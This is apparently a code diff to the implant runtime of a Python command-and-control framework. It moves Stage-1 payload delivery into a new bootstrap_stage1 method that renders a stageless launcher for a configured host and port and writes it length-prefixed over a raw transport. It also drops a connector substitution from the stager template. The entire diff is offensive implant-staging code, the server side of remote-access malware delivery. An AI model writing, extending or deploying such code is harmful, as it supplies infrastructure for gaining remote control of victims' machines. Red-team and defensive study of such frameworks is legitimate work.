@@ -1,5 +1,6 @@
 """Python client implant extension, runtime adapter, and asset processor."""
 
+import struct
 from collections.abc import Mapping
 from pathlib import Path
 from typing import Final
@@ -172,19 +173,31 @@ class PySocketRuntime(contract.IImplantRuntime):
             kind=kind,
         )
 
+    def bootstrap_stage1(self, raw_transport: contract.ITransport, /) -> None:
+        """Transmit the Stage-1 Python client (with connector) over the raw transport."""
+
+        if self._implant_config.launcher_kind is not config.LauncherKind.STAGED:
+            return
+
+        stageless_bytes = self._processor.render_launcher(
+            self._implant_config.host,
+            self._implant_config.port,
+            acknowledge=self._expected_ack,
+            kind=config.LauncherKind.STAGELESS,
+            client_connector=self._client_connector,
+        )
+        stage1_payload = core.decode_staged_payload(stageless_bytes)
+
+        if len(stage1_payload) > config.MAX_TLV_FRAME_SIZE:
+            raise config.ConnectionHandshakeError(
+                f"Stage-1 payload exceeds maximum size of {config.MAX_TLV_FRAME_SIZE} bytes.",
+                expected_ack=self._expected_ack,
+            )
+
+        raw_transport.write(struct.pack(">I", len(stage1_payload)) + stage1_payload)
+
     def create_connection(self, transport: contract.ITransport, /) -> contract.IConnection:
         """Create a py_socket connection for an accepted transport channel."""
-
-        stage1_payload: bytes | None = None
-        if self._implant_config.launcher_kind is config.LauncherKind.STAGED:
-            stageless_bytes = self._processor.render_launcher(
-                self._implant_config.host,
-                self._implant_config.port,
-                acknowledge=self._expected_ack,
-                kind=config.LauncherKind.STAGELESS,
-                client_connector="",
-            )
-            stage1_payload = core.decode_staged_payload(stageless_bytes)
 
         return PySocketConnection(
             transport,
@@ -192,7 +205,7 @@ class PySocketRuntime(contract.IImplantRuntime):
             self._processor,
             expected_ack=self._expected_ack,
             timeout=self._implant_config.timeout or config.DEFAULT_CONNECTION_TIMEOUT,
-            stage1_payload=stage1_payload,
+            stage1_payload=None,
         )
 
 
@@ -236,14 +249,12 @@ class PySocketProcessor(core.AssetProcessor):
             except OSError as error:
                 raise config.ConnectionError(f"Failed to read stager script: {error}") from error
 
-            with_connector = stager_template.replace('"$DECLUSOR_TRANSPORT_CONNECTOR"', connector_code)
             rendered = util.format_template(
-                with_connector,
+                stager_template,
                 HOST=host,
                 PORT=str(port),
                 DECLUSOR_HOST=host,
                 DECLUSOR_PORT=str(port),
-                DECLUSOR_MAX_TLV_FRAME_SIZE=str(config.MAX_TLV_FRAME_SIZE),
             )
 
             return rendered.strip().encode("utf-8")
